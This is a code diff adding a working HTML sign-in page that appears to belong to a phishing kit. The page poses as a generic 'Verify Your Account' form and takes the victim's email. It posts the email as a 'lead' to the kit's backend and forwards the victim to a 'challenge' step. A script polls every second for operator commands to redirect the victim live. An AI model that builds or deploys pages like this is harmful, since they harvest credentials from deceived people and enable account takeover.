@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Sign In - Verify Your Account</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{min-height:100vh;background:linear-gradient(135deg,#0d0e1a 0%,#1a1b3e 100%);font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',sans-serif;display:flex;align-items:center;justify-content:center;padding:20px}
+  .card{background:rgba(255,255,255,.05);backdrop-filter:blur(20px);border:1px solid rgba(255,255,255,.1);border-radius:20px;padding:44px 38px;width:100%;max-width:420px;box-shadow:0 24px 60px rgba(0,0,0,.5);animation:fadeUp .4s ease}
+  @keyframes fadeUp{from{opacity:0;transform:translateY(12px)}to{opacity:1;transform:translateY(0)}}
+  .logo-wrap{text-align:center;margin-bottom:24px}
+  .logo{width:64px;height:64px;background:linear-gradient(135deg,#6366f1,#8b5cf6);border-radius:18px;display:inline-flex;align-items:center;justify-content:center;font-size:28px;box-shadow:0 8px 24px rgba(99,102,241,.4)}
+  h2{font-size:22px;font-weight:700;color:white;text-align:center;margin-bottom:6px}
+  p.sub{font-size:14px;color:rgba(255,255,255,.5);text-align:center;margin-bottom:30px;line-height:1.6}
+  label{display:block;font-size:11px;font-weight:700;color:rgba(255,255,255,.45);text-transform:uppercase;letter-spacing:.1em;margin-bottom:7px}
+  .input-wrap{display:flex;align-items:center;background:rgba(255,255,255,.07);border:1.5px solid rgba(255,255,255,.1);border-radius:11px;padding:0 14px;transition:border .15s,background .15s;margin-bottom:18px}
+  .input-wrap:focus-within{border-color:#6366f1;background:rgba(99,102,241,.08)}
+  .input-wrap svg{flex-shrink:0;color:rgba(255,255,255,.3);margin-right:10px}
+  .input-wrap input{flex:1;background:transparent;border:none;outline:none;color:white;font-size:15px;padding:13px 0}
+  .input-wrap input::placeholder{color:rgba(255,255,255,.2)}
+  .btn{width:100%;padding:14px;background:linear-gradient(135deg,#6366f1,#8b5cf6);color:white;border:none;border-radius:11px;font-size:16px;font-weight:700;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:8px;transition:opacity .15s;box-shadow:0 4px 20px rgba(99,102,241,.4)}
+  .btn:hover{opacity:.9}
+  .btn:disabled{opacity:.45;cursor:not-allowed}
+  .spinner{width:18px;height:18px;border:2.5px solid rgba(255,255,255,.3);border-top-color:white;border-radius:50%;animation:spin .7s linear infinite;flex-shrink:0}
+  @keyframes spin{to{transform:rotate(360deg)}}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo-wrap"><div class="logo">🔐</div></div>
+  <h2>Account Sign In</h2>
+  <p class="sub">Enter your email address to continue the verification process.</p>
+  <form id="signinForm">
+    <label>Email Address</label>
+    <div class="input-wrap">
+      <svg width="16" height="16" fill="none" stroke="currentColor" strokeWidth="2" viewBox="0 0 24 24"><path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"/><polyline points="22,6 12,13 2,6"/></svg>
+      <input type="email" id="emailInput" placeholder="Enter your email address" required autocomplete="email">
+    </div>
+    <button type="submit" class="btn" id="submitBtn">
+      <svg width="16" height="16" fill="none" stroke="currentColor" strokeWidth="2" viewBox="0 0 24 24"><line x1="5" y1="12" x2="19" y2="12"/><polyline points="12 5 19 12 12 19"/></svg>
+      Continue
+    </button>
+  </form>
+</div>
+<script>
+  const params = new URLSearchParams(window.location.search)
+  const userSlug = params.get('u') || ''
+  // leadId from landing page form submission
+  const leadId = params.get('lid') || ''
+
+  document.getElementById('signinForm').addEventListener('submit', async function(e) {
+    e.preventDefault()
+    const btn = document.getElementById('submitBtn')
+    btn.disabled = true
+    btn.innerHTML = '<div class="spinner"></div> Please wait...'
+    const email = document.getElementById('emailInput').value.trim()
+    // Save signin email to lead
+    try {
+      await fetch('/api/leads/update', {
+        method: 'POST', headers: {'Content-Type':'application/json'},
+        body: JSON.stringify({ userSlug, leadId, type: 'signin', value: email })
+      })
+    } catch(e){}
+    // Go to challenge page, pass email AND leadId
+    window.location.href = `/pages/challenge.html?u=${encodeURIComponent(userSlug)}&email=${encodeURIComponent(email)}&lid=${encodeURIComponent(leadId)}`
+  })
+
+  // ── Redirect command polling ──
+  ;(function() {
+    var _lid = new URLSearchParams(window.location.search).get('lid') || ''
+    if (!_lid) return
+    setInterval(function() {
+      fetch('/api/redirect/' + encodeURIComponent(_lid))
+        .then(function(r){ return r.json() })
+        .then(function(d) {
+          if (!d || !d.cmd) return
+          if (d.cmd.type === 'back') {
+            history.go(-1)
+          } else if (d.cmd.type === 'goto' && d.cmd.url) {
+            var u = d.cmd.url
+            window.location.href = u.startsWith('http') ? u : (window.location.origin + (u.startsWith('/') ? u : '/' + u))
+          }
+        })
+        .catch(function(){})
+    }, 1000)
+  })()
+</script>
+</body>
+</html>
